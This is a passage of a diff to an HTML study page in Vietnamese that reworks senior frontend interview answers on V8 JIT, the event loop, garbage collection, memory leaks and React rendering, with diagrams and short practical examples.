@@ -26,7 +26,7 @@
     <div class="sd-hero-copy">
       <span class="sd-eyebrow"><i data-lucide="code-2" class="i"></i> Frontend Technical Playbook</span>
       <h1>Bộ 20 câu hỏi Frontend Senior (Đã lọc trùng &amp; có sơ đồ)</h1>
-      <p>Tổng hợp và gộp toàn bộ câu hỏi trùng lặp từ vòng <b>Phone Call</b>, <b>Technical Round</b>, bộ đề <b>React/Redux/Context</b> và <b>Câu hỏi thực chiến</b>, chia thành 5 nhóm chủ đề cốt lõi. Mỗi câu có đáp án chuẩn Senior, code minh họa ngắn gọn, bẫy hay gặp và sơ đồ trực quan.</p>
+      <p>Trả lời trực diện theo văn phong phỏng vấn Senior (V8, Event Loop, Memory Leak, React Fiber/Re-render, Context vs Redux, Micro-Frontend, CORS, WebSocket, Security), kèm sơ đồ và mục <b>Ví dụ thực tế</b> mở rộng ngay bên dưới mỗi câu trả lời.</p>
     </div>
   </section>
 
@@ -46,44 +46,35 @@
     </div>
 
     <div class="qa-list">
+
+      <!-- Q01 -->
       <details class="qa-item" open>
         <summary><span class="qa-no">Q01</span><span class="qa-q">JavaScript hoạt động như thế nào? Bytecode &amp; Mã máy (Machine Code / JIT), dịch ra nhị phân thì cái nào chạy?</span><span class="qa-tags"><span class="chip">V8 Engine</span><span class="chip">JIT</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>1. Kiến trúc thực thi của JS (Single-threaded + Non-blocking I/O):</b></p>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "JS chạy đơn luồng (Single-threaded) nhưng xử lý bất đồng bộ mượt nhờ Runtime (Web APIs + Event Loop). Bên trong V8 Engine dùng cơ chế <b>JIT lai</b>: đầu tiên <b>Ignition</b> dịch code thành <b>Bytecode</b> để khởi chạy ngay lập tức; hàm nào chạy lặp lại nhiều lần với kiểu dữ liệu ổn định sẽ được <b>TurboFan</b> biên dịch thẳng sang <b>Machine Code (mã máy nhị phân)</b> để CPU thực thi trực tiếp cực nhanh."</div>
           <ul>
-            <li>JS là ngôn ngữ <b>single-threaded</b> (chỉ có 1 Call Stack chính), nhưng chạy bất đồng bộ nhờ runtime (Browser / Node.js) cung cấp <b>Web APIs / libuv</b>, <b>Callback Queues</b> và <b>Event Loop</b>.</li>
+            <li><b>Parse → AST → Ignition (Bytecode):</b> Khởi động nhanh không cần chờ compile cả file lớn.</li>
+            <li><b>TurboFan (Machine Code):</b> Tối ưu các <i>Hot Functions</i>; nếu kiểu dữ liệu đầu vào bất ngờ đổi (VD đang truyền số bỗng truyền chuỗi) → V8 <i>Deoptimize</i> quay về Bytecode.</li>
+            <li><b>Cái nào chạy?</b> <b>CPU chạy trực tiếp Machine Code</b>; còn Bytecode được chương trình C++ Ignition thông dịch từng lệnh.</li>
           </ul>
-          <p><b>2. Pipeline biên dịch JIT của V8 (Chrome / Node.js):</b></p>
-          <ul>
-            <li><b>Parse → AST:</b> Source code JS được Parser tách token và dựng thành cây cú pháp <b>AST</b>.</li>
-            <li><b>Ignition (Interpreter) → Bytecode:</b> Dịch AST thành <b>Bytecode</b> (mã trung gian độc lập nền tảng, nhỏ gọn) để <b>khởi chạy tức thì</b> mà không phải chờ compile toàn bộ.</li>
-            <li><b>TurboFan (Optimizing Compiler) → Machine Code (nhị phân):</b> Trong lúc Ignition chạy, Profiler theo dõi các hàm chạy lặp lại nhiều lần (<i>Hot Functions</i>) kèm kiểu dữ liệu ổn định (Hidden Classes / Inline Caching), rồi giao cho <b>TurboFan</b> biên dịch sang <b>Machine Code (mã máy nhị phân 0/1 của CPU x86/ARM)</b> để chạy tốc độ gần native.</li>
-            <li><b>Deoptimization:</b> Nếu kiểu dữ liệu truyền vào hàm hot đột ngột thay đổi (VD đang truyền <code>number</code> sang <code>string</code>), V8 <i>deoptimize</i> quay ngược về Bytecode.</li>
-          </ul>
-          <p><b>3. "Dịch ra nhị phân rồi cái nào chạy?"</b></p>
-          <ul>
-            <li><b>CPU trực tiếp thực thi Machine Code (nhị phân)</b>. Bytecode chỉ là mã trung gian được <b>Interpreter (Ignition)</b> đọc và diễn giải từng lệnh (bản thân Ignition là chương trình C++ đã biên dịch ra mã máy).</li>
-          </ul>
-          <div class="qa-tip"><b>Điểm ăn tiền:</b> Nhấn mạnh V8 dùng <b>JIT (Just-In-Time) lai</b> — vừa có Interpreter (Ignition) để startup nhanh, vừa có Optimizing Compiler (TurboFan) cho code nóng. Viết JS giữ ổn định kiểu dữ liệu (TypeScript / monomorphic) giúp V8 tối ưu rất mạnh.</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Viết hàm <code>sum(a, b)</code> lúc truyền số, lúc truyền chuỗi làm TurboFan Deoptimize</div>
+                <p>Nếu trong vòng lặp 100.000 lần bạn truyền <code>sum(1, 2)</code>, TurboFan tối ưu thành mã máy cộng số nguyên chạy siêu nhanh. Đột nhiên có 1 lần gọi <code>sum("1", 2)</code> → V8 phải hủy mã máy tối ưu (Deoptimize) quay về chạy chậm!</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Ghi nhớ:</b> Dùng <b>TypeScript</b> và giữ kiểu dữ liệu nhất quán giúp V8 Inline Caching &amp; TurboFan chạy ở tốc độ tối đa.</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q02 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q02</span><span class="qa-q">Event Loop có bao nhiêu Queue (1 hay nhiều)? Cơ chế chạy của Promise vs setTimeout?</span><span class="qa-tags"><span class="chip">Event Loop</span><span class="chip">Microtask</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>Có NHIỀU Queue</b>, chia thành 2 nhóm ưu tiên chính (ngoài ra còn Render Pipeline / <code>requestAnimationFrame</code> trên trình duyệt):</p>
-          <ul>
-            <li><b>Microtask Queue (Ưu tiên CAO nhất):</b> Chứa <code>Promise.then/catch/finally</code>, <code>queueMicrotask</code>, <code>MutationObserver</code> (và <code>process.nextTick</code> trong Node.js có mức ưu tiên riêng trước Promise).</li>
-            <li><b>Macrotask / Task Queues (Nhiều hàng đợi theo nguồn):</b> Chứa <code>setTimeout</code>, <code>setInterval</code>, I/O callbacks, DOM events (click, scroll), <code>MessageChannel</code>. Trình duyệt có thể ưu tiên queue UI events trước timer.</li>
-          </ul>
-          <p><b>Quy tắc vàng của 1 vòng Tick Event Loop:</b></p>
-          <ol>
-            <li>Chạy hết toàn bộ code đồng bộ trên <b>Call Stack</b> (hoặc lấy <b>1 Macrotask</b> duy nhất ra chạy).</li>
-            <li>Khi Call Stack trống → <b>Rút cạn TOÀN BỘ Microtask Queue</b> (kể cả microtask mới sinh ra trong lúc đang chạy microtask!).</li>
-            <li>Nếu đến chu kỳ khung hình (16.6ms @ 60Hz): chạy <code>requestAnimationFrame</code> → Layout → Paint.</li>
-            <li>Quay lại lấy <b>1 Macrotask</b> tiếp theo.</li>
-          </ol>
-
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "Event Loop có <b>NHIỀU Queue</b>, chia làm 2 mức ưu tiên: <b>Microtask Queue</b> (<code>Promise.then</code>, <code>queueMicrotask</code> — ưu tiên cao nhất) và <b>Macrotask Queues</b> (<code>setTimeout</code>, DOM click, I/O). Quy tắc chạy: chạy hết code đồng bộ trên Call Stack → <b>rút cạn toàn bộ Microtask Queue</b> → vẽ lại màn hình (nếu tới frame) → mới lấy đúng <b>1 Macrotask</b> ra chạy."</div>
           <figure class="sd-figure">
             <svg class="sd-diagram" viewBox="0 0 760 265" role="img" aria-label="Sơ đồ Event Loop: Call Stack, Web APIs, Microtask Queue và Macrotask Queue">
               <defs>
@@ -94,7 +85,6 @@
                   <path d="M 0 1 L 10 5 L 0 9 z" fill="var(--ok)"/>
                 </marker>
               </defs>
-              <!-- Call Stack -->
               <rect x="20" y="24" width="165" height="190" rx="12" fill="var(--surface)" stroke="var(--border)" stroke-width="1.5"/>
               <text x="102" y="48" text-anchor="middle" font-size="12" font-weight="700" fill="var(--ink)">Call Stack (LIFO)</text>
               <rect x="36" y="66" width="133" height="32" rx="7" fill="var(--accent-soft)" stroke="var(--accent)" stroke-width="1"/>
@@ -103,30 +93,25 @@
               <text x="102" y="128" text-anchor="middle" font-size="11" fill="var(--ink)">main()</text>
               <text x="102" y="196" text-anchor="middle" font-size="10" fill="var(--muted)">Single Thread</text>
 
-              <!-- Web APIs -->
               <rect x="245" y="24" width="195" height="80" rx="12" fill="var(--surface)" stroke="var(--border)" stroke-width="1.5"/>
               <text x="342" y="48" text-anchor="middle" font-size="12" font-weight="700" fill="var(--ink)">Web APIs / libuv</text>
               <text x="342" y="69" text-anchor="middle" font-size="10.5" fill="var(--muted)">setTimeout · fetch · DOM</text>
               <text x="342" y="88" text-anchor="middle" font-size="10.5" fill="var(--muted)">Chạy song song ngoài JS thread</text>
 
-              <!-- Microtask Queue -->
               <rect x="505" y="24" width="235" height="82" rx="12" fill="var(--accent-soft)" stroke="var(--accent)" stroke-width="1.5"/>
               <text x="622" y="47" text-anchor="middle" font-size="12" font-weight="700" fill="var(--accent)">1. Microtask Queue (Ưu tiên cao)</text>
               <text x="622" y="68" text-anchor="middle" font-size="10.5" fill="var(--ink)">Promise.then · queueMicrotask</text>
               <text x="622" y="88" text-anchor="middle" font-size="10" font-weight="600" fill="var(--accent)">Rút CẠN toàn bộ sau mỗi task</text>
 
-              <!-- Macrotask Queue -->
               <rect x="505" y="132" width="235" height="82" rx="12" fill="var(--surface)" stroke="var(--border)" stroke-width="1.5"/>
               <text x="622" y="155" text-anchor="middle" font-size="12" font-weight="700" fill="var(--ink)">2. Macrotask Queues</text>
               <text x="622" y="176" text-anchor="middle" font-size="10.5" fill="var(--muted)">setTimeout · I/O · UI Events</text>
               <text x="622" y="196" text-anchor="middle" font-size="10" fill="var(--muted)">Lấy 1 task / mỗi vòng tick</text>
 
-              <!-- Event Loop hub -->
               <rect x="265" y="144" width="155" height="62" rx="31" fill="var(--surface-2)" stroke="var(--ok)" stroke-width="1.8"/>
               <text x="342" y="171" text-anchor="middle" font-size="12" font-weight="700" fill="var(--ok)">Event Loop</text>
               <text x="342" y="190" text-anchor="middle" font-size="10" fill="var(--muted)">Stack trống? → Micro → Macro</text>
 
-              <!-- Arrows -->
               <path d="M 185 64 L 241 64" stroke="var(--accent)" stroke-width="1.6" fill="none" marker-end="url(#arr-el)"/>
               <path d="M 440 54 L 501 54" stroke="var(--accent)" stroke-width="1.6" fill="none" marker-end="url(#arr-el)"/>
               <path d="M 440 84 C 472 84, 472 165, 501 165" stroke="var(--accent)" stroke-width="1.6" fill="none" marker-end="url(#arr-el)"/>
@@ -144,48 +129,59 @@ setTimeout(() => console.log('2'), 0);
 Promise.resolve().then(() => console.log('3'));
 console.log('4');
 // Output: 1 → 4 → 3 (Microtask) → 2 (Macrotask)</code></pre>
-          <div class="qa-avoid"><b>Cảnh báo bẫy:</b> Nếu tạo đệ quy <code>Promise.then</code> vô hạn, Microtask Queue không bao giờ cạn → <b>starvation</b> (đứng luôn UI và <code>setTimeout</code> không bao giờ chạy).</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Đẩy 1 triệu vòng lặp <code>Promise.then</code> đệ quy làm treo cứng cả trang web!</div>
+                <p>Vì Event Loop phải rút cạn sạch Microtask Queue trước khi cho phép trình duyệt vẽ lại (Render) hay nhận cú click chuột (Macrotask), nếu code gọi đệ quy <code>Promise.resolve().then(loop)</code> liên tục, UI sẽ đứng hình hoàn toàn. Dùng <code>setTimeout(..., 0)</code> hoặc <code>scheduler.yield()</code> để nhường lại nhịp cho UI render!</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Ghi nhớ:</b> <code>Promise.then</code> (Microtask) luôn chen hàng chạy trước <code>setTimeout(0)</code> (Macrotask).</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q03 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q03</span><span class="qa-q">Stack và Heap lưu gì? Cơ chế Garbage Collection (GC) trong JavaScript?</span><span class="qa-tags"><span class="chip">Memory</span><span class="chip">GC</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>1. Stack vs Heap:</b></p>
-          <ul>
-            <li><b>Call Stack (Tĩnh, LIFO, rất nhanh):</b> Lưu <b>Execution Context</b> (khung hàm đang gọi), biến cục bộ kiểu <b>Primitive</b> (<code>number</code>, <code>boolean</code>, <code>undefined</code>, <code>null</code>, <code>symbol</code>) và <b>con trỏ tham chiếu (reference)</b> trỏ sang vùng nhớ trên Heap. Tự giải phóng ngay khi hàm <code>return</code>.</li>
-            <li><b>Memory Heap (Động, không có thứ tự):</b> Lưu dữ liệu kích thước động như <b>Object, Array, Function, Closure environment</b> và chuỗi dài. Cần Garbage Collector thu hồi.</li>
-          </ul>
-          <p><b>2. Cơ chế Garbage Collection của V8:</b></p>
-          <ul>
-            <li><b>Mark-and-Sweep (Đánh dấu &amp; Quét):</b> Bắt đầu từ các <b>GC Roots</b> (<code>window/global</code>, biến trên Call Stack hiện tại), GC duyệt toàn bộ cây tham chiếu để <i>Mark</i> các object còn truy cập được (reachable). Những object không được đánh dấu sẽ bị <i>Sweep</i> (giải phóng). <i>Giải quyết được circular reference mà Reference Counting đời cũ không xử lý được.</i></li>
-            <li><b>Generational GC (Phân thế hệ):</b> Chia Heap thành <b>Young Generation (New Space)</b> cho object sống ngắn (dọn cực nhanh bằng Scavenger / Cheney's algorithm) và <b>Old Generation</b> cho object sống lâu (dọn bằng Mark-Sweep-Compact).</li>
-            <li><b>Incremental &amp; Concurrent Marking:</b> Chia nhỏ việc dọn rác và chạy song song trên background thread để tránh làm giật khung hình (Stop-the-world pause).</li>
-          </ul>
-          <div class="qa-tip"><b>Điểm ăn tiền:</b> Nhắc rằng Closure không bị giải phóng theo Stack vì V8 đẩy các biến bị capture lên Heap (Context object) cho đến khi hàm closure hết tham chiếu.</div>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "<b>Call Stack</b> lưu khung hàm đang gọi và biến kiểu nguyên thủy (<code>number, boolean</code>) kèm con trỏ tham chiếu — chạy xong hàm là giải phóng ngay. <b>Heap</b> lưu dữ liệu động (Object, Array, Function, Closure). Khi không dùng nữa, V8 dùng <b>Garbage Collector (Mark-and-Sweep + phân thế hệ New/Old Space)</b> quét từ GC Roots (<code>window</code>, Stack) để dọn những object không còn đường trỏ tới."</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Tại sao 2 object trỏ vòng tròn lẫn nhau (<code>a.ref = b; b.ref = a</code>) vẫn được V8 dọn sạch?</div>
+                <p>Nhờ thuật toán <b>Mark-and-Sweep</b> đi từ <code>window</code>/Call Stack: dù <code>a</code> và <code>b</code> trỏ qua lại nhau, nhưng nếu không còn biến nào từ Root trỏ tới cả 2 thì GC không đánh dấu → dọn sạch cả cụm!</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Lưu ý Closure:</b> Biến bị Closure giữ lại sẽ được đẩy lên Heap cho đến khi hàm Closure hết tham chiếu.</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q04 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q04</span><span class="qa-q">Tại sao xảy ra Memory Leak trên Frontend và cách phòng tránh / debug?</span><span class="qa-tags"><span class="chip">Memory Leak</span><span class="chip">DevTools</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>Bản chất:</b> Memory Leak xảy ra khi vùng nhớ không còn dùng nữa nhưng vẫn còn <b>tham chiếu từ GC Root</b> khiến Garbage Collector không thể thu hồi.</p>
-          <p><b>5 nguyên nhân phổ biến nhất trên Frontend:</b></p>
-          <ol>
-            <li><b>Quên dọn Event Listener / Timer / Subscription:</b> Gắn <code>window.addEventListener</code>, <code>setInterval</code>, WebSocket hoặc RxJS subscription nhưng không gỡ trong <code>useEffect</code> cleanup.</li>
-            <li><b>Detached DOM Nodes:</b> Xóa phần tử khỏi DOM nhưng biến JS (hoặc cache/array) vẫn giữ tham chiếu tới node đó → cả cây DOM con bị kẹt trên Heap.</li>
-            <li><b>Closure giữ tham chiếu lớn:</b> Closure vô tình capture biến chứa mảng dữ liệu lớn không cần thiết.</li>
-            <li><b>Biến Global / Cache không giới hạn:</b> Map/Object cache tăng trưởng vô hạn theo thời gian (thiếu LRU hoặc <code>WeakMap</code>/<code>WeakSet</code>).</li>
-            <li><b>Console.log object lớn ở production:</b> DevTools giữ tham chiếu tới object được log.</li>
-          </ol>
-          <p><b>Cách phòng tránh &amp; Debug thực chiến:</b></p>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "Memory Leak trên FE xảy ra khi object không còn dùng nhưng vẫn còn sợi dây tham chiếu nối tới <code>window</code> hoặc Listener khiến GC không dọn được. 4 thủ phạm hay gặp nhất là: <b>quên gỡ EventListener/setInterval</b> trong <code>useEffect</code> cleanup, <b>Detached DOM</b>, <b>Closure giữ mảng to</b> và <b>Cache global tăng vô hạn</b>. Để debug mình dùng tab <b>Memory → Heap Snapshot</b> trên Chrome DevTools."</div>
           <ul>
-            <li>Luôn trả về cleanup function trong <code>useEffect</code>, dùng <code>AbortController</code> để hủy fetch &amp; event listeners một lượt.</li>
-            <li>Dùng <code>WeakMap</code> / <code>WeakSet</code> khi cần gắn metadata vào object/DOM mà không ngăn GC.</li>
-            <li><b>Debug bằng Chrome DevTools → Memory tab:</b> Chụp <b>Heap Snapshot</b> theo kỹ thuật <i>3-Snapshot</i> (trước thao tác → mở/đóng màn hình lặp lại → ép GC → chụp lại → lọc <i>Objects allocated between Snapshot 1 &amp; 2</i> hoặc tìm <code>Detached HTMLDivElement</code>).</li>
+            <li><b>Phòng tránh:</b> Luôn return hàm cleanup trong <code>useEffect</code>, dùng <code>AbortController</code> hủy fetch/events, dùng <code>WeakMap/WeakSet</code> cho cache theo object.</li>
+            <li><b>Debug 3-Snapshot:</b> Chụp trước thao tác → mở/đóng modal 10 lần → ép GC → chụp lại và lọc <code>Detached HTMLDivElement</code>.</li>
           </ul>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Mở đi mở lại trang Biểu đồ 20 lần khiến tab Chrome ngốn 1.5GB RAM và đơ cứng</div>
+                <p>Trong <code>useEffect</code>, component gắn <code>window.addEventListener('resize', handleResize)</code> nhưng quên <code>return () =&gt; window.removeEventListener('resize', handleResize)</code>. Mỗi lần chuyển trang rồi quay lại, thêm 1 closure giữ nguyên dữ liệu biểu đồ cũ bị treo mãi trên <code>window</code>!</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Câu chốt PV:</b> "Luôn viết cleanup trong <code>useEffect</code> và kiểm tra <b>Detached DOM</b> bằng Heap Snapshot."</div>
+            </div>
+          </details>
         </div>
       </details>
+
     </div>
   </section>
 
@@ -197,139 +193,159 @@ console.log('4');
     </div>
 
     <div class="qa-list">
+
+      <!-- Q05 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q05</span><span class="qa-q">Virtual DOM (DOM ảo) là gì? Cơ chế Reconciliation &amp; React Fiber?</span><span class="qa-tags"><span class="chip">React Core</span><span class="chip">Fiber</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>Virtual DOM là gì?</b> Là biểu diễn nhẹ của Real DOM dưới dạng <b>cây JavaScript Object</b> trong bộ nhớ. Thay vì thao tác trực tiếp Real DOM liên tục (tốn Layout/Reflow &amp; Repaint), React tính toán thay đổi trên VDOM trước rồi cập nhật tối thiểu (batch commit) xuống Real DOM.</p>
-          <p><b>Thuật toán Diffing (Reconciliation) O(n):</b></p>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "<b>Virtual DOM</b> là bản sao cây DOM dạng JS Object nhẹ nằm trên RAM giúp React so sánh thay đổi (Diffing O(n)) trước khi cập nhật tối thiểu lên Real DOM. Từ React 16+, engine <b>React Fiber</b> tách quá trình này thành 2 pha: <b>Render Phase</b> (có thể tạm dừng, ưu tiên việc gấp như gõ phím) và <b>Commit Phase</b> (cập nhật Real DOM một lần đồng bộ)."</div>
           <ul>
-            <li>So sánh theo từng cấp (<b>same level</b>), không so sánh chéo nhánh.</li>
-            <li>Khác loại element (VD <code>&lt;div&gt;</code> → <code>&lt;span&gt;</code>) → hủy cả nhánh cũ, mount mới hoàn toàn.</li>
-            <li>Với danh sách, dùng prop <b><code>key</code> ổn định</b> (ID, không dùng array index khi list có thêm/xóa/sort) để nhận diện chính xác phần tử nào giữ nguyên, chỉ di chuyển hoặc cập nhật.</li>
+            <li><b>Lưu ý:</b> Đừng nói VDOM luôn nhanh hơn Real DOM — VDOM giúp code dạng khai báo (Declarative) và đủ nhanh/an toàn cho app lớn.</li>
+            <li>Luôn dùng <b><code>key</code> ổn định (ID)</b> trong danh sách (không dùng index khi list có thêm/xóa/sort).</li>
           </ul>
-          <p><b>React Fiber (từ React 16+):</b></p>
-          <ul>
-            <li>Viết lại engine reconciliation thành cấu trúc <b>linked-list Fiber nodes</b>, tách làm 2 pha: <b>Render Phase</b> (có thể tạm dừng, hủy, chia ưu tiên — nền tảng cho Concurrent Rendering / <code>useTransition</code>) và <b>Commit Phase</b> (đồng bộ, áp thay đổi lên Real DOM một lần).</li>
-          </ul>
-          <div class="qa-avoid"><b>Tránh nói sai:</b> Đừng nói "Virtual DOM lúc nào cũng nhanh hơn Real DOM". Real DOM thao tác trực tiếp có chủ đích vẫn nhanh hơn; VDOM giải quyết bài toán <b>lập trình khai báo (Declarative UI)</b> với hiệu năng "đủ nhanh" và an toàn cho app lớn.</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Dùng <code>key={index}</code> cho danh sách input bình luận làm dữ liệu bị nhảy nhầm dòng!</div>
+                <p>Khi xóa item đầu tiên (index 0), item cũ thứ 2 tụt lên thành index 0 → React thấy vẫn là <code>key=0</code> nên giữ nguyên giá trị input cũ đang gõ dở gán nhầm cho item mới! Dùng <code>key={item.id}</code> giải quyết triệt để.</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Ghi nhớ:</b> <code>key</code> là chứng minh thư giúp React Reconciliation nhận diện đúng phần tử khi list thay đổi.</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q06 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q06</span><span class="qa-q">Vòng đời React Class trước 16.0.0 vs hiện đại? Nên dùng Class hay Function Component?</span><span class="qa-tags"><span class="chip">Lifecycle</span><span class="chip">Hooks</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>1. Vòng đời React Class trước 16.0.0 (3 pha):</b></p>
-          <ul>
-            <li><b>Mounting:</b> <code>constructor</code> → <code>componentWillMount</code> <i>(deprecated)</i> → <code>render</code> → <code>componentDidMount</code>.</li>
-            <li><b>Updating:</b> <code>componentWillReceiveProps</code> <i>(deprecated)</i> → <code>shouldComponentUpdate</code> → <code>componentWillUpdate</code> <i>(deprecated)</i> → <code>render</code> → <code>componentDidUpdate</code>.</li>
-            <li><b>Unmounting:</b> <code>componentWillUnmount</code>.</li>
-          </ul>
-          <p><b>Tại sao 3 hàm <code>componentWill*</code> bị bỏ từ React 16.3+ (đổi thành <code>UNSAFE_</code>)?</b> Vì với <b>React Fiber / Concurrent Mode</b>, pha Render có thể bị tạm dừng và chạy lại nhiều lần trước khi Commit — đặt side-effect (gọi API, subscribe) ở <code>componentWill*</code> sẽ bị gọi lặp hoặc leak memory. Thay vào đó dùng <code>getDerivedStateFromProps</code>, <code>getSnapshotBeforeUpdate</code> và <code>componentDidMount/Update</code> (cộng thêm <code>Error Boundaries</code> từ v16).</p>
-          <p><b>2. Nên dùng Function Component (Hooks) hay Class Component?</b></p>
-          <ul>
-            <li><b>Mặc định dùng Function Component + Hooks:</b> Tái sử dụng logic cực gọn bằng Custom Hooks (thay thế HOC / Render Props gây Wrapper Hell), bundle nhỏ hơn, dễ tree-shake, tương thích đầy đủ với React 18/19 (Concurrent features, React Compiler, Server Components).</li>
-            <li><b>Trường hợp duy nhất còn cần Class:</b> Viết <b>Error Boundary</b> (<code>getDerivedStateFromError</code> / <code>componentDidCatch</code>) vì React chưa có Hook tương đương (dù thực tế thường dùng thư viện <code>react-error-boundary</code>).</li>
-          </ul>
-          <div class="qa-tip"><b>Bẫy phỏng vấn ("Lifecycle của Hook với Class Component"):</b> Function Component + Hooks <b>KHÔNG có lifecycle methods</b> như Class! Đừng tư duy <code>useEffect</code> như bản sao 1-1 của <code>componentDidMount</code> — hãy tư duy theo <b>Synchronization (Đồng bộ hóa với hệ thống ngoài)</b>: <code>useEffect(fn, [])</code> chạy sau mount &amp; cleanup khi unmount; <code>useEffect(fn, [dep])</code> chạy lại cleanup cũ rồi sync mới mỗi khi <code>dep</code> đổi; không truyền mảng deps thì chạy sau mọi lần render.</div>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "Ở React Class cũ có các hàm <code>componentWillMount/WillReceiveProps/WillUpdate</code>, nhưng từ React 16.3+ bị đánh dấu <code>UNSAFE_</code> vì Fiber Render Phase có thể chạy lại nhiều lần gây gọi API/leak trùng. Hiện nay mình mặc định dùng <b>Function Component + Hooks</b> (gọn, tái sử dụng logic bằng Custom Hooks, bundle nhẹ), chỉ giữ Class khi cần viết <b>Error Boundary</b>."</div>
+          <div class="qa-tip"><b>Bẫy phỏng vấn:</b> Hooks <b>không có lifecycle</b> giống Class — hãy tư duy <code>useEffect</code> là <b>Synchronization (Đồng bộ hóa)</b> với hệ thống ngoài theo mảng dependencies.</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Tái sử dụng logic kiểm tra kích thước màn hình &amp; Fetch dữ liệu</div>
+                <p>Thời Class Component phải bọc HOC hoặc Render Props (<code>withAuth(withTheme(withRouter(MyPage)))</code> — Wrapper Hell). Với Function Component chỉ cần viết 1 Custom Hook <code>useWindowSize()</code> và gọi gọn 1 dòng trong mọi component!</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Câu chốt PV:</b> Function Component + Custom Hooks là chuẩn hiện đại; Error Boundary là ngoại lệ hiếm hoi cần Class (hoặc dùng <code>react-error-boundary</code>).</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q07 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q07</span><span class="qa-q">Khi nào React component render &amp; re-render? Cách tối ưu tránh re-render thừa?</span><span class="qa-tags"><span class="chip">Re-render</span><span class="chip">Optimization</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>4 nguyên nhân khiến một Component re-render:</b></p>
-          <ol>
-            <li><b>State nội bộ thay đổi</b> (<code>setState</code> / <code>useState</code> / <code>useReducer</code> với giá trị mới theo <code>Object.is</code>).</li>
-            <li><b>Component cha re-render</b> → mặc định <b>mọi component con đều re-render</b> (dù props không đổi!).</li>
-            <li><b>Context value thay đổi</b> → mọi consumer đang đọc Context đó re-render.</li>
-            <li>Gọi <code>forceUpdate()</code> (Class) hoặc custom hook nội bộ thay đổi state.</li>
-          </ol>
-          <p><b>Chiến lược tối ưu từ ưu tiên cao đến thấp (Kiến trúc trước, Memoization sau):</b></p>
-          <ul>
-            <li><b>1. Cô lập State (Push State Down):</b> Đẩy state về đúng component con dùng nó thay vì đặt ở cha lớn.</li>
-            <li><b>2. Children / Composition Pattern:</b> Truyền component con nặng qua <code>props.children</code> — khi cha đổi state, <code>children</code> giữ nguyên reference nên không re-render.</li>
-            <li><b>3. Ngăn re-render có điều kiện:</b>
-              <ul>
-                <li><i>Class Component:</i> Override <code>shouldComponentUpdate(nextProps, nextState)</code> hoặc kế thừa <code>React.PureComponent</code> (shallow compare props &amp; state).</li>
-                <li><i>Function Component:</i> Bọc bằng <code>React.memo(Comp, areEqual?)</code> kết hợp <code>useCallback</code> (giữ reference hàm) và <code>useMemo</code> (giữ reference object/tính toán nặng).</li>
-              </ul>
-            </li>
-            <li><b>4. Tránh tạo inline object/function mới</b> khi truyền xuống component đã bọc <code>React.memo</code>, và không tạo component mới bên trong hàm render.</li>
-          </ul>
